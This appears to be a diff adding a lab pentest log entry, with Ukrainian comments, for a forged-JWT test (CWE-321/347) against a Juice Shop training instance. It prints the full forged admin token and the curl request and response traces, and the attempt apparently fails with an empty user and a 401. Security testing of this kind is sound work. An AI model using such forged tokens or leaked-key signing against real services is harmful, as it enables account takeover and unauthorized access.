@@ -1,0 +1,30 @@
+### V2 — Forged Signed JWT (CWE-321/347)
+# Підроблений токен на rsa_lord@juice-sh.op, підписаний ВІДОМИМ privateKey
+$ GET /rest/user/whoami?fields=id,email,role  (Cookie: token=<forged>)
+*   Trying 172.19.0.2:3000...
+* Connected to juiceshop (172.19.0.2) port 3000 (#0)
+> GET /rest/user/whoami?fields=id,email,role HTTP/1.1
+> Host: juiceshop:3000
+> User-Agent: curl/7.88.1
+> Accept: */*
+> Cookie: token=eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6InJzYV9sb3JkQGp1aWNlLXNoLm9wIiwicm9sZSI6ImFkbWluIn0sImlhdCI6MTc5Nzc4MDcwMSwiZXhwIjoxNzk3ODAyMzAxfQ.V45_lhhGv4RQVeF9GroPyMSh8eNnrhyxh8b-HFd60-2gxoqZW_NMjxeF9OuJhEeOCbf_3uQ1oizxmqyHiT12nodldG-bI68z2_G5ivQ3YcGw2vxdaGWy0t7jiFOPmX0qjsMkgKbsFPzrwURHAKl3MInBCwW1lg45RDPFXRIuKMI
+> 
+< HTTP/1.1 200 OK
+< Access-Control-Allow-Origin: *
+< X-Content-Type-Options: nosniff
+< X-Frame-Options: SAMEORIGIN
+< Permissions-Policy: payment=(self)
+< X-Recruiting: /#/jobs
+< Content-Type: application/json; charset=utf-8
+< Content-Length: 11
+< ETag: W/"b-/5bSboVjVhGw3qRgvUfZjE1r1Ns"
+< Vary: Accept-Encoding
+< Date: Sun, 20 Dec 2026 15:31:41 GMT
+< Connection: keep-alive
+< Keep-Alive: timeout=5
+< 
+{ [11 bytes data]
+* Connection #0 to host juiceshop left intact
+{"user":{}}
+$ GET /api/Users  (Authorization: Bearer <forged>)  — ендпоінт за isAuthorized
+HTTP 401
